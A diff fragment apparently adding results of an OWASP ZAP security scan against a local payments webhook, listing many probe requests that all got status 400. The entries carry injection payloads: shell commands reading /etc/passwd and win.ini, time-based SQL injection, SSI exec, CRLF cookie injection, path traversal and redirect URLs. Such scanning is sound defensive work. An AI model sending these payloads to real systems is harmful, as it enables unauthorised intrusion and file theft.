+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe'\u0026timeout \/T 15.0\u0026'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1753",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe'\u0026type %SYSTEMROOT%\\\\win.ini\u0026'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "793",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe'(\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "878",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe') UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1711",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe';cat \/etc\/passwd;'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1788",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe';get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2322",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe';sleep 15.0;'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2384",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe';start-sleep -s 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2363",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe'|timeout \/T 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1760",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe'|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1427",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe) ' WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "871",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe) UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1464",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe) WAITFOR DELAY '0:0:15' (\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1419",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe) WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1434",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe) \\\" WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1452",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe)) ' WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1442",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe)) WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1459",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe)) \\\" WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "643",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe0W45pz4p\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "780",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1683",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;cat \/etc\/passwd;\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1792",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;get-help #\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1777",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2293",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;sleep 15.0;\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2389",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;start-sleep -s 15.0 #\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2370",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe;start-sleep -s 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1283",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" \/ (DBMS_SESSION.SLEEP(15)) \/ \\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1189",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" \/ \\\"java.lang.Thread.sleep\\\"(15000) \/ \\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1026",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" \/ sleep(15) \/ \\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "864",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1409",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" WAITFOR DELAY '0:0:15' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1047",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" and 0 in (select sleep(15) ) -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1067",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\" where 0 in (select sleep(15) ) -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "765",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1690",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"\u0026cat \/etc\/passwd\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2300",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"\u0026sleep 15.0\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2343",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"\u0026timeout \/T 15.0\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1739",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"\u0026type %SYSTEMROOT%\\\\win.ini\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1697",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\";cat \/etc\/passwd;\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1783",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\";get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2307",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\";sleep 15.0;\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2378",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\";start-sleep -s 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2350",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"|timeout \/T 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1746",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe\\\"|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2335",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe|timeout \/T 15.0\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1731",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"John Doe|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2563",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"Set-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "499",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"URL='http:\/\/4868525311495878545.owasp.org'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "100",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"WEB-INF\/web.xml\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "108",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"WEB-INF\\\\web.xml\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2536",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"ZAP %1!s%2!s%3!s%4!s%5!s%6!s%7!s%8!s%9!s%10!s%11!s%12!s%13!s%14!s%15!s%16!s%17!s%18!s%19!s%20!s%21!n%22!n%23!n%24!n%25!n%26!n%27!n%28!n%29!n%30!n%31!n%32!n%33!n%34!n%35!n%36!n%37!n%38!n%39!n%40!n\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2522",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2530",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"ZAP%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "758",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1901",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1604",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"+response.write(775,760*896,180)+\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2787",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"\/><xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1153",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"; select \\\"java.lang.Thread.sleep\\\"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1568",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var=\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "605",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"><!--#EXEC cmd=\\\"dir \\\\\\\"--><\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "592",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"><!--#EXEC cmd=\\\"ls \/\\\"--><\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1350",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1167",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\"java.lang.Thread.sleep\\\"(15000)\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "123",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\\WEB-INF\\\\web.xml\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "146",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"\\\\webhook\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1914",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"]]>\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2592",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any?\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2578",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any?\\r\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2604",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any?\\r\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2585",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2571",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any\\r\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2599",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"any\\r\\nSet-cookie: Tamper=dccb9e36-8c4b-4897-b04f-d73f72816c1a\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "85",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"c:\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "23",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"c:\/Windows\/system.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "93",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"c:\\\\\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "40",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"c:\\\\Windows\\\\system.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1336",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1328",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1668",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"cat \/etc\/passwd\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1770",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "527",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/\\\\4868525311495878545.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "274",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "261",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "280",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "267",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "288",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"http:\/\/www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "484",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"https:\/\/4868525311495878545%2eowasp%2eorg\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "478",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"https:\/\/4868525311495878545.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "506",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"https:\/\/4868525311495878545.owasp.org\/?John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "522",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"https:\/\/\\\\4868525311495878545.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2504",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
